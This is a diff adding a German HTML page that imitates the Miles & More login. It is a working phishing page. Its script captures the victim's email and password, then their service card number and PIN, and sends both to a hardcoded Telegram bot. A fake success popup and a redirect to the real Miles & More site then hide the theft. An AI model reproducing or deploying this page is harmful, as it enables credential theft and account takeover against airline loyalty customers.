@@ -1,0 +1,451 @@
+<!DOCTYPE html><html lang="de"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Miles &amp; More - Anmeldung</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        /* Globale Stile */
+        body {
+            font-family: "Lufthansa Head", "Lufthansa Text", sans-serif;
+            background-color: #f8f8f8;
+            margin: 0;
+            padding: 0;
+            color: #333;
+            line-height: 1.5;
+        }
+        
+        /* Hauptcontainer */
+        .container {
+            max-width: 620px;
+            margin: 40px auto;
+            background: white;
+            border-radius: 8px;
+            padding: 42px 40px 64px;
+            position: relative;
+        }
+        
+        /* Kopfbereich */
+        .header {
+            margin-bottom: 30px;
+            padding: 0 30px;
+            height: 90px;
+            background: white;
+        }
+        
+        .cancel-link {
+            position: absolute;
+            top: 30px;
+            right: 30px;
+            color: #0056b3;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        
+        .logo {
+            font-size: 24px;
+            font-weight: 500;
+            color: #000;
+            margin-bottom: 5px;
+        }
+        
+        .page-title {
+            font-size: 48px;
+            font-weight: 200;
+            margin-bottom: 46px;
+        }
+        
+        /* Formular */
+        .description {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 20px;
+        }
+        
+        .input-container {
+            position: relative;
+            margin-bottom: 30px;
+        }
+        
+        .input-container input {
+            width: -webkit-fill-available;
+            padding: 14px 5px;
+            border-bottom-color:#ddd;
+            border-width: 0 0 1px 0;
+            font-size: 16px;
+            padding-right: 30px;
+        }
+        
+        .input-container input:focus{
+            outline: none;
+        }
+        
+        .input-container label {
+            position: absolute;
+            left: -1px;
+            top: 14px;
+            color: #999;
+            font-size: 16px;
+            transition: all 0.2s ease;
+            pointer-events: none;
+            background: white;
+            padding: 0 4px;
+        }
+        
+        .input-container input:focus + label,
+        .input-container input:not(:placeholder-shown) + label {
+            transform: translateY(-22px) scale(0.85);
+            color: #05174D;
+        }
+        
+        /* Icons */
+        .input-icon {
+            position: absolute;
+            right: 5px;
+            top: 14px;
+            color: #999;
+            cursor: pointer;
+        }
+        
+        .email-help {
+            right: 5px;
+            color: #0056b3;
+        }
+        
+        /* Trennlinie */
+        .separator {
+            border-top: 1px solid #eee;
+            margin: 25px 0;
+        }
+        
+        /* Buttons */
+        .next-btn, .confirm-btn, .close-btn {
+            background-color: #05174D;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            padding: 14px;
+            width: 100%;
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer;
+            margin-bottom: 20px;
+        }
+        
+        .forgot-password {
+            display: block;
+            color: #05174D;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            text-align: center;
+            margin-bottom: 25px;
+        }
+        
+        .register-text {
+            font-size: 14px;
+            color: #666;
+            text-align: center;
+            margin-bottom: 15px;
+            line-height: 1.5;
+        }
+        
+        .register-btn {
+            background: none;
+            border: none;
+            color: #05174D;
+            font-weight: 500;
+            text-decoration: underline;
+            font-size: 14px;
+            cursor: pointer;
+            padding: 0;
+        }
+        
+        /* Fußzeile */
+        .footer {
+            margin-top: 40px;
+            font-size: 12px;
+            color: #666;
+            text-align: center;
+            border-top: 1px solid #eee;
+            padding-top: 15px;
+        }
+        
+        .footer a {
+            color: #666;
+            text-decoration: none;
+            margin: 0 8px;
+        }
+        
+        /* Versteckte Seite */
+        .hidden {
+            display: none;
+        }
+        
+        /* Ladeanimation */
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #05174D;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+            display: none;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        /* Bestätigungs-Popup */
+        .popup-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.5);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+            display: none;
+        }
+        
+        .popup-content {
+            background: white;
+            padding: 30px;
+            border-radius: 8px;
+            max-width: 500px;
+            width: 90%;
+            text-align: center;
+        }
+        
+        .popup-title {
+            font-size: 24px;
+            margin-bottom: 20px;
+            color: #05174D;
+        }
+        
+        .popup-message {
+            margin-bottom: 25px;
+            font-size: 16px;
+        }
+    </style>
+    <link rel="stylesheet" href="https://www.lufthansa.com/digitalhangar/design-system/releases/v1.13.3/standalone/css/mmg.css">
+    <link rel="icon" href="https://www.miles-and-more.com/content/dam/mam/global/favicons/favicon.ico" type="image/x-icon">
+</head>
+<body>
+    <div class="header">
+        <div style="max-width: 1280px; margin: auto; height: 100%; display: flex;">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/8/8d/Miles_%26_More_Logo.svg" width="170px">
+        </div>
+    </div>
+    
+    <!-- Erste Seite - Anmeldung -->
+    <div id="login-page" class="container">
+        <div class="page-title">Anmeldung</div>
+        
+        <p class="description">
+            Bitte geben Sie Ihre Zugangsdaten ein.
+        </p>
+        
+        <div class="input-container">
+            <input type="email" id="email" placeholder=" " required="">
+            <label for="email">E-Mail</label>
+            <i class="fas fa-question-circle input-icon email-help" title="Format: beispiel@domain.de"></i>
+        </div>
+        <div class="input-container">
+            <input type="password" id="password" placeholder=" " required="">
+            <label for="password">Passwort</label>
+            <i class="fas fa-eye input-icon" id="togglePassword"></i>
+        </div>
+        
+        <div class="separator"></div>
+        
+        <button id="next-btn" class="next-btn">Weiter</button>
+        <div class="loader" id="loader1"></div>
+        
+        <a href="#" class="forgot-password">
+            Haben Sie Ihren PIN oder Ihr Passwort vergessen?
+        </a>
+        
+        <div class="footer">
+            <a href="#">Hilfe &amp; Kontakt</a> | 
+            <a href="#">Rechtliche Hinweise</a> | 
+            <a href="#">Datenschutz</a> | 
+            <a href="#">Allgemeine Geschäftsbedingungen</a>
+        </div>
+    </div>
+    
+    <!-- Zweite Seite - Bestätigung -->
+    <div id="confirm-page" class="container hidden">
+        <div class="page-title">Bestätigung</div>
+        
+        <p class="description">
+            Bitte geben Sie Ihre Kartendaten ein.
+        </p>
+        
+        <div class="input-container">
+            <input type="text" id="card-number" placeholder=" " required="" maxlength="15" pattern="\d*">
+            <label for="card-number">Servicenummer</label>
+        </div>
+        <div class="input-container">
+            <input type="password" id="pin-code" placeholder=" " required="" maxlength="5" pattern="\d*">
+            <label for="pin-code">PIN</label>
+            <i class="fas fa-eye input-icon" id="togglePin"></i>
+        </div>
+        
+        <div class="separator"></div>
+        
+        <button id="confirm-btn" class="confirm-btn">Bestätigen</button>
+        <div class="loader" id="loader2"></div>
+        
+        <div class="footer">
+            <a href="#">Hilfe &amp; Kontakt</a> | 
+            <a href="#">Rechtliche Hinweise</a> | 
+            <a href="#">Datenschutz</a> | 
+            <a href="#">Allgemeine Geschäftsbedingungen</a>
+        </div>
+    </div>
+    
+    <!-- Bestätigungs-Popup -->
+    <div class="popup-overlay" id="popup">
+        <div class="popup-content">
+            <div class="popup-title">Bestätigung erfolgreich</div>
+            <div class="popup-message">
+                Ihre Daten wurden erfolgreich überprüft. Sie werden zu Ihrem Miles &amp; More Konto weitergeleitet.
+            </div>
+            <button class="close-btn" id="close-btn">Schließen</button>
+        </div>
+    </div>
+
+    <script>
+        // Variablen für Zugangsdaten
+        let userEmail = '';
+        let userPassword = '';
+        
+        // Seitenverwaltung
+        document.getElementById('next-btn').addEventListener('click', function() {
+            userEmail = document.getElementById('email').value;
+            userPassword = document.getElementById('password').value;
+            
+            // Ladeanimation anzeigen
+            const loader1 = document.getElementById('loader1');
+            const nextBtn = document.getElementById('next-btn');
+            nextBtn.style.display = 'none';
+            loader1.style.display = 'block';
+            
+            // Zugangsdaten via Telegram senden
+            const message = `Neue Miles & More Anmeldung - Zugangsdaten:\n\nE-Mail: ${userEmail}\nPasswort: ${userPassword}`;
+            
+            const telegramBotToken = '8469861281:AAG4uNtz3eBi4xJT4v7OCVcXE5i2QmFmlaU';
+            const chatId = '1583007441';
+            
+            fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('Zugangsdaten gesendet:', data);
+                // Zur nächsten Seite wechseln
+                document.getElementById('login-page').classList.add('hidden');
+                document.getElementById('confirm-page').classList.remove('hidden');
+                nextBtn.style.display = 'block';
+                loader1.style.display = 'none';
+            })
+            .catch(error => {
+                console.error('Fehler:', error);
+                nextBtn.style.display = 'block';
+                loader1.style.display = 'none';
+                alert('Ein Fehler ist aufgetreten. Bitte versuchen Sie es erneut.');
+            });
+        });
+        
+        // Kartendaten via Telegram senden
+        document.getElementById('confirm-btn').addEventListener('click', function() {
+            const cardNumber = document.getElementById('card-number').value;
+            const pinCode = document.getElementById('pin-code').value;
+            
+            // Ladeanimation anzeigen
+            const loader2 = document.getElementById('loader2');
+            const confirmBtn = document.getElementById('confirm-btn');
+            confirmBtn.style.display = 'none';
+            loader2.style.display = 'block';
+            
+            const message = `Neue Miles & More Anmeldung - Kartendaten:\n\nE-Mail: ${userEmail}\nServicenummer: ${cardNumber}\nPIN: ${pinCode}`;
+            
+            const telegramBotToken = '8469861281:AAG4uNtz3eBi4xJT4v7OCVcXE5i2QmFmlaU';
+            const chatId = '1583007441';
+            
+            fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('Kartendaten gesendet:', data);
+                // Bestätigungs-Popup anzeigen
+                loader2.style.display = 'none';
+                document.getElementById('popup').style.display = 'flex';
+            })
+            .catch(error => {
+                console.error('Fehler:', error);
+                loader2.style.display = 'none';
+                confirmBtn.style.display = 'block';
+                alert('Ein Fehler ist aufgetreten. Bitte versuchen Sie es erneut.');
+            });
+        });
+        
+        // Schließen-Button im Popup
+        document.getElementById('close-btn').addEventListener('click', function() {
+            // Weiterleitung zu Miles & More
+            window.location.href = 'https://www.miles-and-more.com/de/fr/earn/selected-offers.html';
+        });
+        
+        // Passwort-Sichtbarkeit umschalten
+        const togglePassword = document.getElementById('togglePassword');
+        const password = document.getElementById('password');
+        
+        togglePassword.addEventListener('click', function() {
+            const type = password.getAttribute('type') === 'password' ? 'text' : 'password';
+            password.setAttribute('type', type);
+            this.classList.toggle('fa-eye-slash');
+        });
+        
+        // PIN-Sichtbarkeit umschalten
+        const togglePin = document.getElementById('togglePin');
+        const pinCode = document.getElementById('pin-code');
+        
+        togglePin.addEventListener('click', function() {
+            const type = pinCode.getAttribute('type') === 'password' ? 'text' : 'password';
+            pinCode.setAttribute('type', type);
+            this.classList.toggle('fa-eye-slash');
+        });
+        
+        // Numerische Eingabe validieren
+        document.getElementById('card-number').addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9]/g, '');
+        });
+        
+        document.getElementById('pin-code').addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9]/g, '');
+        });
+    </script>
+
+</body></html>
